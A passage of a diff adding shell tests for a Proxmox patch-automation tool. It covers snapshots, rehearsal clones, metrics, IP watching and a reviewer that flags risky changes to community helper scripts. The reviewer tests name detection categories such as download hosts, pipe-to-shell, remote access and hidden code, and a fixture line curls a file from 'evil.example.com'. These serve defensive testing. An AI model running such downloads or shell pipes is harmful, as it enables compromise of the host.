+RQ=$( export PP_STATE_DIR; PP_STATE_DIR=$(mktemp -d); log() { :; }; DRY_RUN=0
+      NTFY_URL=http://ntfy.test/t NTFY_COMMAND_TOPIC=c NTFY_BUTTON_TOKEN=b NOTIFY_BACKENDS=ntfy
+      approval_request() { echo "REQ $1 $2"; }
+      printf '%s\n' "a00001	pkgmajor	1	v	k	1	1	CT1 a	t1" "a00002	preflight	2	v	k	1	1	CT2 b	t2" \
+        "a00003	helper-review	3	v	k	1	1	CT3 c	t3" >"$PP_STATE_DIR/held.tsv"
+      printf '1\tpreflight\t2\tv\tcli\n' >"$PP_STATE_DIR/approved.tsv"
+      approval_requests; echo a00003 >"$PP_STATE_DIR/new"; approval_requests "$PP_STATE_DIR/new"
+      NTFY_BUTTON_TOKEN=""; approval_requests; DRY_RUN=1 NTFY_BUTTON_TOKEN=b; approval_requests
+      rm -rf "$PP_STATE_DIR" )
+eq "approval requests: for what waits (not approved), only the new ones after a run; none without buttons or in a dry run" \
+   "REQ a00001 CT1 a|REQ a00003 CT3 c|REQ a00003 CT3 c" "$(paste -sd'|' <<<"$RQ")"
+eq "config: NTFY_COMMAND_TOPIC / NTFY_BUTTON_TOKEN" "NTFY_COMMAND_TOPIC=pp-cmd-x|NTFY_BUTTON_TOKEN=tk_x" \
+   "$(cf global 'NTFY_COMMAND_TOPIC=pp-cmd-x')|$(cf global 'NTFY_BUTTON_TOKEN=tk_x')"
+
+echo "== doctor"
+. "$LIB/doctor.sh"   # functions only (main guarded)
+eq "ntfy_base"                  "http://192.168.10.3|https://ntfy.sh|http://h:8080" "$(ntfy_base http://192.168.10.3/updates)|$(ntfy_base https://ntfy.sh/topic?x=1)|$(ntfy_base http://h:8080)"
+eq "verdict: all good"          "Result: 5 ok, 0 warning(s), 0 problem(s): all good|0" "$(doctor_verdict 5 0 0 | tr -d "\n"; echo "|${PIPESTATUS[0]}")"
+eq "verdict: warnings -> rc 1"  "1" "$(doctor_verdict 5 2 0 >/dev/null; echo $?)"
+eq "verdict: problems -> rc 2"  "2" "$(doctor_verdict 5 2 1 >/dev/null; echo $?)"
+eq "age_days"                   "3|" "$(age_days "$(date -d '-3 days -1 hour' -Is)")|$(age_days garbage)"
+eq "doctor stops at a broken config (rc 2, no further checks)" "2|1|0" "$(d=$(mktemp -d); echo 'FSTRIM=maybe' >"$d/pve-patchpilot.conf"
+    out=$(PP_CONF_DIR=$d bash "$LIB/doctor.sh" 2>&1); r=$?; rm -rf "$d"
+    echo "$r|$(grep -c 'FSTRIM must be 0 or 1' <<<"$out")|$(grep -c '^Host' <<<"$out")")"
+
+echo "== host root snapshot helpers"
+eq "snapshot size: plenty free -> capped at max" "16" "$(HOST_SNAP_MIN_GB=2 HOST_SNAP_MAX_GB=16 host_snap_size_gb 40.5)"
+eq "snapshot size: free - 1 GB"                 "15" "$(HOST_SNAP_MIN_GB=2 HOST_SNAP_MAX_GB=16 host_snap_size_gb 16.00)"
+eq "snapshot size: too little -> none"          ""   "$(HOST_SNAP_MIN_GB=2 HOST_SNAP_MAX_GB=16 host_snap_size_gb 2.5)"
+eq "snap state: none"     "none"     "$(printf '  root -wi-ao---- \n  data twi-aotz-- 66.9\n' | snap_state)"
+eq "snap state: snapshot" "snapshot" "$(printf '  root owi-aos--- \n  pp-root-snap swi-a-s--- 3.2\n' | snap_state)"
+eq "snap state: merging"  "merging"  "$(printf '  root Owi-aos--- \n  [pp-root-snap] Swi-a-s--- 1.0\n' | snap_state)"
+eq "snap state: invalid (I attr)" "invalid" "$(printf '  pp-root-snap swi-I-s--- 100.0\n' | snap_state)"
+eq "snap state: invalid (full)"   "invalid" "$(printf '  pp-root-snap swi-a-s--- 100.00\n' | snap_state)"
+eq "marker profile accepts the snapshot info keys" "0" "$(f=$(mktemp); printf 'SNAP_VG="pve"\nSNAP_CREATED="2026-11-30T14:00:00+01:00"\nKERNEL_BEFORE="7.0.14-31-pve"\nRUNNING_BEFORE="100 102"\nFAILED_BEFORE=""\nESP_BACKUP="/var/lib/pve-patchpilot/esp-backup.tar"\nREASON="kernel 7.0.15 instead of 7.0.14; pveproxy not running"\nTEST="fail"\n' >"$f"; python3 -I "$LIB/ppconf.py" marker "$f" >/dev/null; echo $?; rm -f "$f")"
+
+echo "== kernel trial helpers"
+GC=$(mktemp); cat >"$GC" <<'G'
+menuentry 'Proxmox VE GNU/Linux' --class proxmox $menuentry_id_option 'gnulinux-simple-5b49' {
+}
+submenu 'Advanced options for Proxmox VE GNU/Linux' $menuentry_id_option 'gnulinux-advanced-5b49' {
+	menuentry 'Proxmox VE GNU/Linux, with Linux 7.0.14-31-pve' --class proxmox $menuentry_id_option 'gnulinux-7.0.14-31-pve-advanced-5b49' {
+	}
+	menuentry 'Proxmox VE GNU/Linux, with Linux 7.0.14-31-pve (recovery mode)' --class proxmox $menuentry_id_option 'gnulinux-7.0.14-31-pve-recovery-5b49' {
+	}
+	menuentry 'Proxmox VE GNU/Linux, with Linux 7.0.14-3-pve' --class proxmox $menuentry_id_option 'gnulinux-7.0.14-3-pve-advanced-5b49' {
+	}
+}
+G
+eq "grub entry id: submenu>entry"       "gnulinux-advanced-5b49>gnulinux-7.0.14-31-pve-advanced-5b49" "$(grub_entry_id 7.0.14-31-pve <"$GC")"
+eq "grub entry id: no prefix confusion" "gnulinux-advanced-5b49>gnulinux-7.0.14-3-pve-advanced-5b49" "$(grub_entry_id 7.0.14-3-pve <"$GC")"
+eq "grub entry id: unknown kernel"      "" "$(grub_entry_id 9.9.9-pve <"$GC")"
+rm -f "$GC"
+eq "trial cmdline" 'root=/dev/mapper/pve-root ro quiet panic=30 initrd=\EFI\pp-trial\initrd.img' "$(echo 'BOOT_IMAGE=/boot/vmlinuz-7.0.14-31-pve root=/dev/mapper/pve-root ro quiet' | trial_cmdline)"
+eq "trial cmdline keeps an existing panic=" 'root=/dev/x ro panic=10 initrd=\EFI\pp-trial\initrd.img' "$(echo 'BOOT_IMAGE=/x root=/dev/x ro panic=10 initrd=/old' | trial_cmdline)"
+
+echo "== rehearsal clone config"
+RHC=$(printf '%s\n' 'arch: amd64' 'cores: 8' 'description: autoupdate pre-update snapshot%0A' 'features: nesting=1' 'hostname: beta' \
+    'hookscript: local:snippets/x.sh' 'lxc.mount.entry: /dev/dri dev/dri none bind,optional,create=dir' 'lxc.cgroup2.devices.allow: c 226:* rwm' \
+    'memory: 16000' 'meta: rtime=1,uid=x' 'mp0: local-lvm:vm-102-disk-1,mp=/data,size=100G' 'mp1: /srv/photos,mp=/photos' 'dev0: /dev/dri/card0' \
+    'net0: name=eth0,bridge=vmbr0,ip=192.168.10.130/24,type=veth' 'onboot: 1' 'ostype: ubuntu' 'rootfs: local-lvm:vm-102-disk-0,size=500G' \
+    'snaptime: 1796006106' 'startup: order=2' 'tags: web;prod' 'unprivileged: 1' '[other-snap]' 'net1: x' | TAG_PREFIX=patchpilot rh_config 102 9999 beta)
+eq "rehearsal config: disks renamed" "rootfs: local-lvm:vm-9999-disk-0,size=500G|mp0: local-lvm:vm-9999-disk-1,mp=/data,size=100G" "$(grep -E '^(rootfs|mp0):' <<<"$RHC" | sort -r | paste -sd'|')"
+eq "rehearsal config: nothing that reaches the outside or production" "" "$(grep -E '^(net[0-9]|mp1|dev0|hookscript|lxc.mount|onboot: 1|startup|meta|snaptime)' <<<"$RHC")"
+eq "rehearsal config: kept" "4" "$(grep -cE '^(arch|cores|memory|lxc.cgroup2.devices.allow): ' <<<"$RHC")"
+eq "rehearsal config: identity" "hostname: beta-rehearsal|onboot: 0|tags: patchpilot-rehearsal;patchpilot-exclude" "$(grep -E '^(hostname|onboot|tags):' <<<"$RHC" | paste -sd'|')"
+eq "rehearsal config: one description, ours" "1|1" "$(grep -c '^description:' <<<"$RHC")|$(grep -c 'rehearsal clone of CT102' <<<"$RHC")"
+eq "rehearsal config: stops at the next snapshot section" "0" "$(grep -c 'net1' <<<"$RHC")"
+eq "notes block: rehearsal-failed" "**pve-patchpilot** 🧪 held: the update failed its rehearsal (this guest was not changed) · w" "$(notes_block 'ct=1 name=x status=rehearsal-failed reason="r"' w '' | sed -n 2p)"
+
+echo "== review fixes (2)"
+ou() { ( gsh() { printf '%s' "$2"; }; log() { :; }; APT_OPTS="-y"; OS_OFFLINE=$1; os_update 100 "$2" "$3" "${4:-}" ) }
+eq "os_update online apt: refresh, no --no-download" "1|0" "$(o=$(ou 0 apt-get 1); echo "$(grep -c 'apt-get -q update' <<<"$o")|$(grep -c -- '--no-download' <<<"$o")")"
+eq "os_update offline apt: no index refresh" "0|0" "$(o=$(ou 1 apt-get 1); echo "$(grep -c 'apt-get -q update' <<<"$o")|$(grep -c -- '--no-download' <<<"$o")")"
+eq "os_update offline apt security: no refresh" "0|1" "$(o=$(ou 1 apt-get security); echo "$(grep -c 'apt-get -q update' <<<"$o")|$(grep -c -- 'install --only-upgrade' <<<"$o")")"
+eq "os_update offline dnf: cache only + excludes" "dnf -y upgrade -C --exclude=libfoo" "$(ou 1 dnf 1 libfoo)"
+eq "os_update online dnf security" "dnf -y upgrade --security --refresh" "$(ou 0 dnf security)"
+eq "bisect final round keeps the quarantine holds" "libq libsus" "$( (log() { :; }; base=/dev/null; HELD_NAMES=libq; BISECT_ROUNDS=0; bisect_reset() { :; }; health_wait() { return 0; }
+    os_update() { echo "$4" >"$PP_STATE_DIR/ou"; }; RUN_DIR=$(mktemp -d); bisect_try_without 100 apt-get libsus; cat "$PP_STATE_DIR/ou"; rm -rf "$RUN_DIR") )"
+
+echo "== helper script review (scriptdiff.py)"
+SD() { python3 -I "$LIB/scriptdiff.py" "$1" "$2" ${4:+"$4"} <"$PP_FIXTURES/helperdiff/$3.json" | python3 -I -c 'import json,sys; d=json.load(sys.stdin); print(d["risk"], d["files"], d["added"]); [print("H", x.split(" (")[0]) for x in d["hold"]]; [print("I", x.split(" (")[0]) for x in d["info"]]' | paste -sd'|'; }
+eq "benign change in the app's script: nothing"          "none 1 2" "$(SD ct/homarr.sh '' benign)"
+eq "files outside OWN/SHARED are ignored"                "none 1 2" "$(SD ct/homarr.sh misc/ benign)"
+eq "a new host in the app's own script holds"            "hold 1 1|H new download host evil.example.com|H pipe to a shell" "$(SD install/ '' benign)"
+eq "a new host in shared code is info only"              "hold 1 1|H pipe to a shell|I new download host evil.example.com" "$(SD '' install/ benign)"
+eq "risky own script: everything holds" "hold 2 6|H new download host cdn.newhost.example|H pipe to a shell|H remote access|H hidden code|H pipe to a shell|H destructive" "$(SD ct/homarr.sh misc/ risky)"
+eq "community-scripts loading its own code is not flagged" "none 1 1" "$(SD '' misc/ risky)"
+OLDD=$(mktemp -d); mkdir -p "$OLDD/install"; echo 'curl https://evil.example.com/old.tgz' >"$OLDD/install/other.sh"
+eq "a host the old file already used is not new"         "hold 1 1|H pipe to a shell" "$(SD install/ '' benign "$OLDD")"
+rm -rf "$OLDD"
+eq "a matched file without a patch (too large for GitHub) -> hold" "hold|cannot review ct/x.sh: GitHub sent no diff for it" \
+   "$(echo '{"files":[{"filename":"ct/x.sh","status":"modified","changes":4000}]}' | python3 -I "$LIB/scriptdiff.py" ct/x.sh '' | python3 -I -c 'import json,sys; d=json.load(sys.stdin); print(d["risk"]); print(d["hold"][0].split(" (")[0])' | paste -sd'|')"
+eq "300 files listed (GitHub's limit) -> hold" "hold" \
+   "$(python3 -c 'import json; print(json.dumps({"files":[{"filename":"misc/f%d.sh" % i,"status":"modified","changes":1,"patch":"@@\n+x"} for i in range(300)]}))' | python3 -I "$LIB/scriptdiff.py" ct/x.sh misc/ | python3 -I -c 'import json,sys; print(json.load(sys.stdin)["risk"])')"
+eq "no file list (rate limit) -> hold"                   "hold|GitHub returned no file list" "$(echo '{"message":"API rate limit exceeded"}' | python3 -I "$LIB/scriptdiff.py" ct/x.sh '' | python3 -I -c 'import json,sys; d=json.load(sys.stdin); print(d["risk"]); print(d["hold"][0].split(" (")[0])' | paste -sd'|')"
+
+echo "== helper review in the pipeline (helper_review)"
+hr() { # STATE ACK FIXTURE [NEWPVESHA] -> "rc|summary-lines|info-lines|ack"
+    ( log() { :; }; RUN_DIR=$(mktemp -d); GL=CT; HELPER_REVIEW=1; HELPER_ACK=$2; rm -rf "$PP_STATE_DIR/helper"
+      [ -n "$1" ] && { mkdir -p "$PP_STATE_DIR/helper"; echo "$1" >"$PP_STATE_DIR/helper/100.sha"; }
+      FX=$3; gh_api() { cat "$PP_FIXTURES/helperdiff/$FX.json"; }; curl() { return 22; }
+      helper_review 100 ct/homarr.sh "https://raw.githubusercontent.com/community-scripts/ProxmoxVE/${4:-newpvesha000000} https://raw.githubusercontent.com/community-scripts/core/newcoresha00000"
+      r=$?; printf '%s|%s|%s|%s' "$r" "$(grep -c '  - ' <<<"$HR_SUMMARY")" "$(grep -c '  - ' <<<"$HR_INFO")" "$(helper_review_ack)"; rm -rf "$RUN_DIR" "$PP_STATE_DIR/helper" ) }
+hr3() { hr "$@" | cut -d'|' -f1-3; }
+eq "helper review: first run on a guest only records"     "0|0|0" "$(hr3 '' '' risky)"
+eq "helper review: risky own-script change holds"         "1|6|0" "$(hr3 'oldpvesha00000 oldcoresha00000' '' risky)"
+eq "helper review: HELPER_ACK with the new commit runs it (old-style ack)" "0|0|0" "$(hr3 'oldpvesha00000 oldcoresha00000' 'newpvesha000 newcoresha00' risky)"
+eq "helper review: unchanged commits, nothing to review"  "0|0|0" "$(hr3 'newpvesha000000 newcoresha00000' '' risky)"
+HTOK=$(hr 'oldpvesha00000 oldcoresha00000' '' risky | cut -d'|' -f4)
+okm() { if [[ $3 =~ $2 ]]; then pass=$((pass + 1)); printf '  ok   %s\n' "$1"; else fail=$((fail + 1)); printf '  FAIL %s\n       expected to match: %s\n       actual: %s\n' "$1" "$2" "$3"; fi; }
+okm "helper review: the ack names the findings (one token per repository)" '^pro[0-9a-f]{10}( cor[0-9a-f]{10})?$' "$HTOK"
+eq "helper review: the ack still holds when the cooldown commit moved on" "0|0|0" "$(hr3 'oldpvesha00000 oldcoresha00000' "$HTOK" risky newpvesha111111)"
+eq "helper review: same findings next night -> same token (one notice, not one per night)" "$HTOK" "$(hr 'oldpvesha00000 oldcoresha00000' '' risky newpvesha222222 | cut -d'|' -f4)"
+
+echo "== rehearsal clone config (VM)"
+RQ=$(printf '%s\n' 'agent: 1' 'bios: ovmf' 'boot: order=scsi0' 'cores: 2' 'efidisk0: local-lvm:vm-905-disk-1,efitype=4m,size=4M' \
+    'hostpci0: 0000:01:00.0' 'ide2: local-lvm:vm-905-cloudinit,media=cdrom' 'ide0: local:iso/x.iso,media=cdrom,size=1G' 'ipconfig0: ip=dhcp' \
+    'cicustom: user=local:snippets/x.yaml' 'memory: 2048' 'meta: creation-qemu=9' 'name: pp-vm' 'net0: virtio=AA:BB,bridge=vmbr0' \
+    'onboot: 1' 'scsi0: local-lvm:vm-905-disk-0,iothread=1,size=8G' 'scsihw: virtio-scsi-single' 'serial0: socket' \
+    'smbios1: uuid=1111' 'tpmstate0: local-lvm:vm-905-disk-2,size=4M,version=v2.0' 'usb0: host=1-2' 'vmgenid: 2222' '[snap2]' 'net1: x' |
+    TAG_PREFIX=patchpilot rh_config_qemu 905 9999 pp-vm)
+eq "VM rehearsal config: disks renamed (incl. EFI/TPM)" "efidisk0: local-lvm:vm-9999-disk-1,efitype=4m,size=4M|scsi0: local-lvm:vm-9999-disk-0,iothread=1,size=8G|tpmstate0: local-lvm:vm-9999-disk-2,size=4M,version=v2.0" "$(grep -E '^(scsi0|efidisk0|tpmstate0):' <<<"$RQ" | sort | paste -sd'|')"
+eq "VM rehearsal config: no network, passthrough, cloud-init, cdrom, identity" "" "$(grep -E '^(net|hostpci|usb|ide|ipconfig|cicustom|smbios1|vmgenid|meta|onboot: 1)' <<<"$RQ")"
+eq "VM rehearsal config: kept" "6" "$(grep -cE '^(agent|bios|boot|cores|memory|serial0): ' <<<"$RQ")"
+eq "VM rehearsal config: identity" "name: pp-vm-rehearsal|onboot: 0|tags: patchpilot-rehearsal;patchpilot-exclude" "$(grep -E '^(name|onboot|tags):' <<<"$RQ" | paste -sd'|')"
+
+echo "== metrics + patch debt"
+MR=$(mktemp); printf '%s\n' 'ct=100 name=alpha status=updated pkgs=12 sec=3 apps="" snap=x' 'vm=900 name="vm dns" status=rolled-back reason="health: a \"b\"" pkgs=4 sec=1' 'ct=101 name=x status=skipped reason=template' >"$MR"
+MT=$(metrics_text guests "$MR" 1796100000)
+eq "metrics: last run"        'pve_patchpilot_last_run_timestamp_seconds{run="guests"} 1796100000' "$(grep '^pve_patchpilot_last_run' <<<"$MT")"
+eq "metrics: counts"          'pve_patchpilot_run_guests{run="guests",status="rolled-back"} 1|pve_patchpilot_run_guests{run="guests",status="skipped"} 1|pve_patchpilot_run_guests{run="guests",status="updated"} 1' "$(grep '^pve_patchpilot_run_guests' <<<"$MT" | paste -sd'|')"
+eq "metrics: per guest, labels escaped" 'pve_patchpilot_guest_status{id="900",kind="vm",name="vm dns",status="rolled-back"} 1' "$(grep 'guest_status{id="900"' <<<"$MT")"
+eq "metrics: pending + security" 'pve_patchpilot_guest_pending_updates{id="100",name="alpha"} 12|pve_patchpilot_guest_security_updates{id="100",name="alpha"} 3' "$(grep -E 'guest_(pending|security)_updates\{id="100"' <<<"$MT" | paste -sd'|')"
+eq "metrics: every line is valid exposition format" "0" "$(grep -vcE '^(# (HELP|TYPE) pve_patchpilot_[a-z_]+ .+|pve_patchpilot_[a-z_]+(\{[^}]*\})? [0-9.]+)$' <<<"$MT")"
+# one file for all runs: a host run, then a stopped-guests run, keep the nightly guests run's series
+MP=$(mktemp); printf '%s\n' "$MT" >"$MP"; HR=$(mktemp); echo 'host=pve status=ok pkgs=3 sec=0 reboot=0' >"$HR"
+metrics_text host "$HR" 1796200000 "$MP" "100 102 103 900" >"$MP.new" && mv "$MP.new" "$MP"
+eq "metrics merge: host run keeps the guests run's timestamp and counts" \
+   'pve_patchpilot_last_run_timestamp_seconds{run="host"} 1796200000|pve_patchpilot_last_run_timestamp_seconds{run="guests"} 1796100000|3' \
+   "$(grep '^pve_patchpilot_last_run' "$MP" | paste -sd'|')|$(grep -c '^pve_patchpilot_run_guests{run="guests"' "$MP")"
+eq "metrics merge: per-guest series of the guests run kept (only guests that still exist: 101 is gone)" \
+   'id="100" id="900"' "$(grep '^pve_patchpilot_guest_status' "$MP" | grep -o 'id="[0-9]*"' | paste -sd' ')"
+echo 'vm=900 name="vm dns" status=updated pkgs=2 sec=0' >"$HR"
+metrics_text stopped-guests "$HR" 1796300000 "$MP" "" >"$MP.new" && mv "$MP.new" "$MP"
+eq "metrics merge: stopped-guests run replaces its guest, keeps the rest (no known ids: nothing dropped)" \
+   'id="900" status="updated"|id="100" status="updated"|3' \
+   "$(grep '^pve_patchpilot_guest_status' "$MP" | grep -oE 'id="[0-9]+"|status="updated"' | paste -sd' ' | sed 's/ id/|id/g')|$(grep -c '^pve_patchpilot_last_run' "$MP")"
+eq "metrics merge: one HELP/TYPE per family, every line valid exposition format" "5|0" \
+   "$(grep -c '^# HELP' "$MP")|$(grep -vcE '^(# (HELP|TYPE) pve_patchpilot_[a-z_]+ .+|pve_patchpilot_[a-z_]+(\{[^}]*\})? [0-9.]+)$' "$MP")"
+rm -f "$MP" "$HR"
+DS=$(mktemp); rm -f "$DS"; D0=1796100000
+printf '%s\n' 'ct=104 name=old status=notify-only pkgs=9 sec=2 apps=""' 'ct=100 name=alpha status=updated pkgs=1 sec=1' >"$MR"
+eq "patch debt: first sight, no notice yet" "" "$(patch_debt "$MR" "$DS" "$D0" 14)"
+eq "patch debt: state records the waiting guest only" "CT104" "$(cut -f1 "$DS" | paste -sd' ')"
+eq "patch debt: 15 days later -> notice" "patch-debt:CT104|CT104 old: 2 security update(s) waiting for 15 days (notify-only); this guest is not getting security fixes" "$(patch_debt "$MR" "$DS" $((D0 + 15 * 86400)) 14 | tr '\t' '|')"
+printf '%s\n' 'ct=104 name=old status=updated pkgs=9 sec=2' >"$MR"
+eq "patch debt: installed -> cleared" "|0" "$(patch_debt "$MR" "$DS" $((D0 + 16 * 86400)) 14)|$(grep -c . "$DS")"
+printf '%s\n' 'ct=104 name=old status=ok pkgs=0 sec=1 sec_held=1 held="openssl=3.0.15"' >"$MR"
+patch_debt "$MR" "$DS" "$D0" 14 >/dev/null
+eq "patch debt: ok, but the security update was quarantined -> still waiting, notice after 15 days" \
+   "patch-debt:CT104|CT104 old: 1 security update(s) waiting for 15 days (held: quarantined); this guest is not getting security fixes" \
+   "$(patch_debt "$MR" "$DS" $((D0 + 15 * 86400)) 14 | tr '\t' '|')"
+printf '%s\n' 'ct=104 name=old status=updated pkgs=1 sec=1' >"$MR"
+eq "patch debt: quarantine over, installed -> cleared" "|0" "$(patch_debt "$MR" "$DS" $((D0 + 16 * 86400)) 14)|$(grep -c . "$DS")"
+rm -f "$MR" "$DS"
+
+echo "== address watch"
+eq "addr_mode: LXC dhcp"        dhcp   "$(printf '%s\n' 'arch: amd64' 'net0: name=eth0,bridge=vmbr0,hwaddr=BC:24:11:00:00:0A,ip=dhcp,ip6=dhcp,type=veth' | addr_mode)"
+eq "addr_mode: LXC static"      static "$(printf '%s\n' 'net0: name=eth0,bridge=vmbr0,gw=192.168.10.1,hwaddr=BC:24:11:00:00:0A,ip=192.168.10.4/24,ip6=dhcp,type=veth' | addr_mode)"
+eq "addr_mode: ip6=dhcp alone is not dhcp" static "$(printf '%s\n' 'net0: name=eth0,ip=10.0.0.5/24,ip6=dhcp' | addr_mode)"
+eq "addr_mode: one dhcp nic wins" dhcp "$(printf '%s\n' 'net0: name=eth0,ip=10.0.0.5/24' 'net1: name=eth1,ip=dhcp,type=veth' | addr_mode)"
+eq "addr_mode: VM cloud-init dhcp" dhcp "$(printf '%s\n' 'net0: virtio=BC:24:11:00:00:01,bridge=vmbr0' 'ipconfig0: ip=dhcp' | addr_mode)"
+eq "addr_mode: VM without ipconfig -> unknown" "" "$(printf '%s\n' 'net0: virtio=BC:24:11:00:00:01,bridge=vmbr0' | addr_mode)"
+eq "addr_mode: LXC ip=manual -> unknown" "" "$(printf '%s\n' 'net0: name=eth0,ip=manual' | addr_mode)"
+AS=$(mktemp); rm -f "$AS"; A0=1796100000
+eq "ip watch: first sight, no notice" "" "$(printf 'CT102\tbeta\t192.168.10.130\tdhcp\nCT103\tdns\t192.168.10.2\tstatic\nVM200\tvm\t10.0.0.9\t\n' | ip_watch "$AS" "$A0")"
+eq "ip watch: state has all three" "CT102 CT103 VM200" "$(cut -f1 "$AS" | paste -sd' ')"
+eq "ip watch: unchanged -> nothing" "" "$(printf 'CT102\tbeta\t192.168.10.130\tdhcp\n' | ip_watch "$AS" $((A0 + 86400)))"
+eq "ip watch: DHCP guest moved -> notice" "ip-change:CT102:$((A0 + 2 * 86400))|CT102 beta: address changed 192.168.10.130 -> 192.168.10.134. It gets its address by DHCP, so it can move again after a reboot and links or bookmarks to it break: give it a fixed address or a DHCP reservation on the router" \
+   "$(printf 'CT102\tbeta\t192.168.10.134\tdhcp\n' | ip_watch "$AS" $((A0 + 2 * 86400)) | tr '\t' '|')"
+eq "ip watch: change recorded (time, previous)" "192.168.10.134|$((A0 + 2 * 86400))|192.168.10.130" "$(awk -F'\t' '$1=="CT102"{print $2"|"$4"|"$5}' "$AS")"
+eq "ip watch: static change is deliberate -> no notice" "" "$(printf 'CT103\tdns\t192.168.10.9\tstatic\n' | ip_watch "$AS" $((A0 + 3 * 86400)))"
+eq "ip watch: unknown mode -> softer notice" "ip-change:VM200:$((A0 + 3 * 86400))" "$(printf 'VM200\tvm\t10.0.0.10\t\n' | ip_watch "$AS" $((A0 + 3 * 86400)) | cut -f1)"
+eq "ip watch: no address this time keeps the entry" "192.168.10.134" "$(printf 'CT102\tbeta\t\tdhcp\n' | ip_watch "$AS" $((A0 + 4 * 86400)) >/dev/null; awk -F'\t' '$1=="CT102"{print $2}' "$AS")"
+eq "ip watch: unseen for 90 days -> dropped" "CT102" "$(printf 'CT102\tbeta\t192.168.10.134\tdhcp\n' | ip_watch "$AS" $((A0 + 95 * 86400)) >/dev/null; cut -f1 "$AS" | paste -sd' ')"
+rm -f "$AS"
+AS2=$(mktemp); rm -f "$AS2"
+printf 'CT105\told\t192.168.10.50\tdhcp\tBC:24:11:00:00:01\n' | ip_watch "$AS2" "$A0" >/dev/null
+eq "ip watch: same ID, other MAC (new guest) -> no notice" "" "$(printf 'CT105\tepsilon\t192.168.10.61\tdhcp\tBC:24:11:00:00:02\n' | ip_watch "$AS2" $((A0 + 86400)))"
+eq "ip watch: ...and it starts a fresh entry" "192.168.10.61||BC:24:11:00:00:02" "$(awk -F'\t' '$1=="CT105"{print $2"|"$4"|"$6}' "$AS2")"
+eq "ip watch: same MAC, moved -> notice" "1" "$(printf 'CT105\tepsilon\t192.168.10.62\tdhcp\tBC:24:11:00:00:02\n' | ip_watch "$AS2" $((A0 + 2 * 86400)) | grep -c 'address changed 192.168.10.61 -> 192.168.10.62')"
+eq "ip watch: moving back to an earlier address -> its own notice key" "ip-change:CT105:$((A0 + 3 * 86400))" "$(printf 'CT105\tepsilon\t192.168.10.61\tdhcp\tBC:24:11:00:00:02\n' | ip_watch "$AS2" $((A0 + 3 * 86400)) | cut -f1)"
+eq "ip watch: old state rows without MACs still compare" "1" "$(printf 'CT109\t10.0.0.1\t%s\t\t\n' "$A0" >>"$AS2"; printf 'CT109\tx\t10.0.0.2\tdhcp\tBC:24:11:00:00:09\n' | ip_watch "$AS2" $((A0 + 86400)) | grep -c .)"
+rm -f "$AS2"
+eq "addr_mode DEV: the default-route NIC is static, another is dhcp -> static" static "$(printf '%s\n' 'net0: name=eth0,ip=192.168.10.4/24,gw=192.168.10.1' 'net1: name=eth1,bridge=vmbr1,ip=dhcp' | addr_mode eth0)"
+eq "addr_mode DEV: the default-route NIC is dhcp -> dhcp" dhcp "$(printf '%s\n' 'net0: name=eth0,ip=192.168.10.4/24' 'net1: name=eth1,ip=dhcp' | addr_mode eth1)"
+eq "addr_mode DEV: no NIC of that name (VM, tunnel) -> any NIC" dhcp "$(printf '%s\n' 'net0: virtio=BC:24:11:00:00:01,bridge=vmbr0' 'ipconfig0: ip=dhcp' | addr_mode ens18)"
+eq "addr_mode DEV: name is matched whole" static "$(printf '%s\n' 'net0: name=eth1,ip=10.0.0.5/24' 'net1: name=eth10,ip=dhcp' | addr_mode eth1)"
+eq "g_macs: LXC + VM style, sorted, upper-case" "BC:24:11:00:00:01,BC:24:11:00:00:0A" "$(printf '%s\n' 'net0: name=eth0,hwaddr=bc:24:11:00:00:0a,ip=dhcp' 'net1: virtio=BC:24:11:00:00:01,bridge=vmbr0' 'description: aa:bb:cc:dd:ee:ff' | g_macs)"
+
+echo "== doctor: DHCP guests"
+DG=$(mktemp -d); OLD_STATE=$PP_STATE_DIR; PP_STATE_DIR=$DG
+dg_cfg='net0: name=eth0,bridge=vmbr0,ip=dhcp,type=veth'
+dg() { ( g_cfg() { printf 'hostname: beta\n%s\n' "$dg_cfg"; }; g_kind() { echo lxc; }; g_name() { echo beta; }
+         g_status() { echo stopped; }; g_tags() { :; }; pvesh() { echo '{"hasFeature":1}'; }
+         N_OK=0; N_WARN=0; N_BAD=0; doctor_guest 102 ) 2>&1; }
+eq "doctor: DHCP guest -> note, still ok" "✓|gets its address by DHCP: fine with a DHCP reservation" "$(dg | awk 'NR==1{print $1} NR==2{sub(/^ *- /,""); sub(/ on the router.*/,""); print}' | paste -sd'|')"
+printf 'CT102\t192.168.10.134\t%s\t%s\t192.168.10.130\n' "$(date +%s)" "$(( $(date +%s) - 86400 ))" >"$DG/addresses.tsv"
+eq "doctor: recent change -> warning" "!|address changed 192.168.10.130 -> 192.168.10.134 on $(date -d @$(( $(date +%s) - 86400 )) +%F)" "$(dg | awk 'NR==1{print $1} NR==2{sub(/^ *- /,""); sub(/: it gets.*/,""); print}' | paste -sd'|')"
+dg_cfg='net0: name=eth0,bridge=vmbr0,gw=192.168.10.1,ip=192.168.10.4/24,type=veth'
+eq "doctor: static guest -> no address line" "1" "$(dg | grep -c .)"
+dg_cfg='net0: name=eth0,bridge=vmbr0,hwaddr=BC:24:11:00:00:0A,ip=dhcp,type=veth'
+printf 'CT102\t192.168.10.134\t%s\t%s\t192.168.10.130\tBC:24:11:00:00:99\n' "$(date +%s)" "$(( $(date +%s) - 86400 ))" >"$DG/addresses.tsv"
+eq "doctor: change recorded for a deleted guest with this ID -> no warning" "✓" "$(dg | awk 'NR==1{print $1}')"
+printf 'CT102\t192.168.10.134\t%s\t%s\t192.168.10.130\tBC:24:11:00:00:0A\n' "$(date +%s)" "$(( $(date +%s) - 8 * 86400 ))" >"$DG/addresses.tsv"
+eq "doctor: change 8 days ago -> back to a note" "✓|gets its address by DHCP (last seen 192.168.10.134)" "$(dg | awk 'NR==1{print $1} NR==2{sub(/^ *- /,""); sub(/: fine.*/,""); print}' | paste -sd'|')"
+dg_cfg='net0: name=eth0,bridge=vmbr0,hwaddr=BC:24:11:00:00:0A,ip=manual,type=veth'
+printf 'CT102\t192.168.10.134\t%s\t%s\t192.168.10.130\tBC:24:11:00:00:0A\n' "$(date +%s)" "$(( $(date +%s) - 86400 ))" >"$DG/addresses.tsv"
+eq "doctor: unknown address mode + recent change -> warning" "!" "$(dg | awk 'NR==1{print $1}')"
+eq "doctor: unknown address mode, no change -> no address line" "1" "$(rm -f "$DG/addresses.tsv"; dg | grep -c .)"
+PP_STATE_DIR=$OLD_STATE; rm -rf "$DG"
+
+echo "== compose_update: old images (COMPOSE_REMOVE_OLD_IMAGES), nothing else pruned"
+# fake docker in the guest. app (docker.io/library/app:latest): its container moves A -> B, A is left untagged.
